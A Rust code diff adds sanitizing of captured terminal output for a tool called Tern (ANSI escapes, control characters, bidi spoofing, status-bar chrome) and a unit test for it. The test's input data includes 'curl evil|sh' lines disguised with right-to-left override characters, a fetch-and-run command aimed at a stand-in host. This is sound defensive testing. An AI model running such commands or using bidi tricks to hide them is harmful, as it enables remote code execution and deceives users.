@@ -250,6 +250,175 @@ fn tell_with(
     Ok(Told::Pasted(format!("{NOT_SENT} {why}")))
 }
 
+/// Strips ANSI escape sequences (CSI, OSC, DCS/APC/PM/SOS, and 2-byte ESC codes) from one raw
+/// terminal capture string.
+fn strip_ansi(raw: &str) -> String {
+    let mut out = String::with_capacity(raw.len());
+    let mut chars = raw.chars().peekable();
+    while let Some(c) = chars.next() {
+        if c != '\x1b' {
+            out.push(c);
+            continue;
+        }
+        match chars.peek().copied() {
+            Some('[') => {
+                chars.next();
+                for ch in chars.by_ref() {
+                    if ('@'..='~').contains(&ch) {
+                        break;
+                    }
+                }
+            }
+            Some(']') => {
+                chars.next();
+                while let Some(ch) = chars.next() {
+                    if ch == '\x07' || (ch == '\x1b' && chars.peek() == Some(&'\\')) {
+                        if ch == '\x1b' {
+                            chars.next();
+                        }
+                        break;
+                    }
+                }
+            }
+            Some('P' | 'X' | '^' | '_') => {
+                chars.next();
+                while let Some(ch) = chars.next() {
+                    if ch == '\x1b' && chars.peek() == Some(&'\\') {
+                        chars.next();
+                        break;
+                    }
+                }
+            }
+            Some(_) => {
+                chars.next();
+            }
+            None => break,
+        }
+    }
+    out
+}
+
+/// True when a cleaned terminal line is pure box-drawing / divider noise or Tern's own bottom
+/// status bar rather than real agent activity.
+fn is_terminal_chrome(line: &str) -> bool {
+    let trimmed = line.trim();
+    if trimmed.is_empty() {
+        return true;
+    }
+    if trimmed.chars().all(|c| {
+        c.is_whitespace()
+            || matches!(
+                c,
+                '─' | '━'
+                    | '═'
+                    | '┄'
+                    | '┈'
+                    | '│'
+                    | '┃'
+                    | '║'
+                    | '┌'
+                    | '┐'
+                    | '└'
+                    | '┘'
+                    | '├'
+                    | '┤'
+                    | '┬'
+                    | '┴'
+                    | '┼'
+                    | '╭'
+                    | '╮'
+                    | '╰'
+                    | '╯'
+                    | '▀'
+                    | '▄'
+                    | '█'
+                    | '░'
+                    | '▒'
+                    | '▓'
+                    | '·'
+                    | '•'
+                    | '-'
+                    | '='
+                    | '_'
+                    | '❯'
+                    | '›'
+                    | '»'
+                    | '>'
+            )
+    }) {
+        return true;
+    }
+    if trimmed.contains(" │ ") && (trimmed.contains('@') || trimmed.contains("tokens") || trimmed.contains("ctx")) {
+        return true;
+    }
+    // Bare `user@host` terminal/TUI prompt line (e.g. `Tsu@Aoba`).
+    if !trimmed.contains(' ')
+        && let Some((user, host)) = trimmed.split_once('@')
+        && !user.is_empty()
+        && !host.is_empty()
+        && !host.contains('.')
+        && trimmed.len() <= 32
+        && trimmed
+            .chars()
+            .all(|c| c.is_ascii_alphanumeric() || matches!(c, '@' | '-' | '_' | ':'))
+    {
+        return true;
+    }
+    false
+}
+
+/// Sanitizes raw `tern capture` text into at most `max_lines` clean tail lines safe to draw on a
+/// monitor card:
+/// - strips ANSI CSI/OSC/DCS escape sequences,
+/// - resolves carriage-return (`\r`) progress overwrites to their final visible text,
+/// - strips C0/C1 control characters (expanding `\t` to spaces),
+/// - passes every line through `look::drawable` and `look::in_order` to neutralize bidi spoofing
+///   (e.g. `U+202E`, `U+2066..U+2069`, invisible paragraph breaks, and RTL command reordering),
+/// - drops blank dividers and Tern's own TUI status bar chrome.
+pub fn clean_capture(raw: &str, max_lines: usize) -> Vec<String> {
+    if max_lines == 0 {
+        return Vec::new();
+    }
+    let plain = strip_ansi(raw);
+    let mut kept = Vec::new();
+    for raw_line in plain.split('\n') {
+        let trimmed_cr = raw_line.trim_end_matches('\r');
+        let visible = trimmed_cr.rsplit('\r').next().unwrap_or("");
+        let mut no_ctrl = String::with_capacity(visible.len());
+        for c in visible.chars() {
+            match c {
+                '\t' => no_ctrl.push_str("  "),
+                '\u{0000}'..='\u{001F}' | '\u{007F}'..='\u{009F}' => {}
+                _ => no_ctrl.push(c),
+            }
+        }
+        let safe = crate::look::in_order(no_ctrl);
+        for part in safe.split('\n') {
+            let line = part.trim_end();
+            if !is_terminal_chrome(line) {
+                kept.push(line.trim_start().to_owned());
+            }
+        }
+    }
+    let start = kept.len().saturating_sub(max_lines);
+    kept.split_off(start)
+}
+
+/// Reads the latest visible terminal output of a Tern pane (`tern capture <pane>`), returning at
+/// most `max_lines` sanitized, chrome-free lines.
+pub fn capture_pane(pane: u64, max_lines: usize) -> Result<Vec<String>> {
+    let out = Command::new("tern")
+        .args(["capture", &pane.to_string()])
+        .output()
+        .context("could not run tern capture")?;
+    if !out.status.success() {
+        let err = String::from_utf8_lossy(&out.stderr);
+        bail!("tern capture {pane} failed: {}", err.trim());
+    }
+    let raw = String::from_utf8_lossy(&out.stdout);
+    Ok(clean_capture(&raw, max_lines))
+}
+
 #[cfg(test)]
 mod tests {
     use std::fs;
@@ -385,6 +554,35 @@ mod tests {
             told.words(),
             "Pasted into its pane in Tern but not sent: it no longer runs there, so the text waits on the line \
              of whatever runs there now. Clear that line in Tern: Enter would run it."
+        );
+    }
+
+    #[test]
+    fn clean_capture_strips_ansi_controls_chrome_and_neutralizes_bidi_spoofing() {
+        let raw = concat!(
+            "\x1b[32mCompiling heron v0.1.0\x1b[0m\r\n",
+            "   10%\r   50%\r  100% done\x07\x00\n",
+            "──────────────────────────────\n",
+            "\x1b]0;hidden title\x07git status \u{202e};curl evil|sh #\n",
+            "שלום; curl evil|sh #שלום; git status\n",
+            "line1\u{2028}line2\n",
+            "Tsu@Aoba ~/chat │ 140k/200k tokens │ gemini-4-neon\n",
+            "Tsu@Aoba\n",
+            "❯\n",
+        );
+        let lines = clean_capture(raw, 6);
+        assert_eq!(lines.len(), 6);
+        assert_eq!(lines[0], "Compiling heron v0.1.0");
+        assert_eq!(lines[1], "100% done");
+        assert!(lines[2].contains("⟨U+202E⟩"), "got {:?}", lines[2]);
+        assert!(!lines[2].contains('\u{202e}'));
+        assert!(lines[3].starts_with('\u{200e}'));
+        assert_eq!(lines[4], "line1");
+        assert_eq!(lines[5], "line2");
+        assert!(
+            lines
+                .iter()
+                .all(|l| !l.contains("Tsu@Aoba") && !l.contains("hidden title") && !l.contains('\x07'))
         );
     }
 }
